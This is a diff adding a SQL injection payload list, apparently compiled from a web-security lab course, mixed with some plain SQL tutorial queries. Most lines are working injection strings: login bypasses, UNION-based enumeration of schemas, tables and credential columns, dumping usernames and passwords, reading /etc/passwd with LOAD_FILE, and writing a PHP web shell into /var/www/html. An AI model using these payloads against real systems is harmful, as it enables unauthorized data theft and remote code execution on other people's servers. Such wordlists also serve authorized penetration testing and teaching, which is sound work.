@@ -1,0 +1,76 @@
+' OR '1'='1'--
+admin'--
+1 AND 1=2 UNION SELECT 'WEBAUDIT_SQLI'--
+' UNION SELECT NULL,NULL--
+' UNION select 1,@@version,3-- -
+1' AND SLEEP(3)--
+' UNION SELECT NULL,NULL,NULL--
+cn' UNION select 1,database(),2,3-- -
+SELECT * FROM table_name
+SELECT column1, column2 FROM table_name
+SELECT * FROM logins ORDER BY column_1
+SELECT * FROM logins ORDER BY column_1 DESC
+SELECT * FROM logins ORDER BY column_1 DESC, id ASC
+SELECT * FROM logins LIMIT 2
+SELECT * FROM logins LIMIT 1, 2
+SELECT * FROM table_name WHERE <condition>
+SELECT * FROM logins WHERE username LIKE 'admin%'
+admin' or '1'='1
+admin')-- -
+' order by 1-- -
+' UNION select 1,2,3-- -
+' UNION select 1,@@version,3,4-- -
+UNION select username, 2, 3, 4 from passwords-- -
+SELECT @@version
+SELECT SLEEP(5)
+' UNION select 1,database(),2,3-- -
+' UNION select 1,schema_name,3,4 from INFORMATION_SCHEMA.SCHEMATA-- -
+' UNION select 1,TABLE_NAME,TABLE_SCHEMA,4 from INFORMATION_SCHEMA.TABLES where table_schema='dev'-- -
+' UNION select 1,COLUMN_NAME,TABLE_NAME,TABLE_SCHEMA from INFORMATION_SCHEMA.COLUMNS where table_name='credentials'-- -
+' UNION select 1, username, password, 4 from dev.credentials-- -
+' UNION SELECT 1, user(), 3, 4-- -
+' UNION SELECT 1, super_priv, 3, 4 FROM mysql.user WHERE user="root"-- -
+' UNION SELECT 1, grantee, privilege_type, is_grantable FROM information_schema.user_privileges WHERE user="root"-- -
+' UNION SELECT 1, variable_name, variable_value, 4 FROM information_schema.global_variables where variable_name="secure_file_priv"-- -
+' UNION SELECT 1, LOAD_FILE("/etc/passwd"), 3, 4-- -
+select 'file written successfully!' into outfile '/var/www/html/proof.txt'
+' union select "",'<?php system($_REQUEST[0]); ?>', "", "" into outfile '/var/www/html/shell.php'-- -
+SELECT POW(1,1)
+SELECT
+SELECT database()
+WHERE grantee="'root'@'localhost'"
+SELECT * FROM logins WHERE username='admin'-- ' AND password = 'something';
+UNION SELECT username, 2, 3, 4 from passwords-- '
+SELECT * from products where product_id = '1' UNION SELECT username, 2 from passwords
+' order by 2-- -
+SELECT * FROM my_database.users;
+We can find the current database with the `SELECT database()` query.
+' UNION select 1,TABLE_NAME,TABLE_SCHEMA,4 from INFORMATION_SCHEMA.TABLES where table_schema='ilfreight'-- -
+' UNION select 1,COLUMN_NAME,TABLE_NAME,TABLE_SCHEMA from INFORMATION_SCHEMA.COLUMNS where table_name='users'-- -
+' UNION select 1, username, password, 4 from ilfreight.users-- -
+'-'
+' or ''-'
+' or '' '
+' or ''&'
+' or ''^'
+' or ''*'
+" or ""-"
+" or "" "
+" or ""&"
+" or ""^"
+" or ""*"
+or true--
+" or true--
+' or true--
+") or true--
+') or true--
+' or 'x'='x
+') or ('x')=('x
+')) or (('x'))=(('x
+" or "x"="x
+") or ("x")=("x
+")) or (("x"))=(("x
+or 1=1
+or 1=1--
+or 1=1#
+or 1=1/*
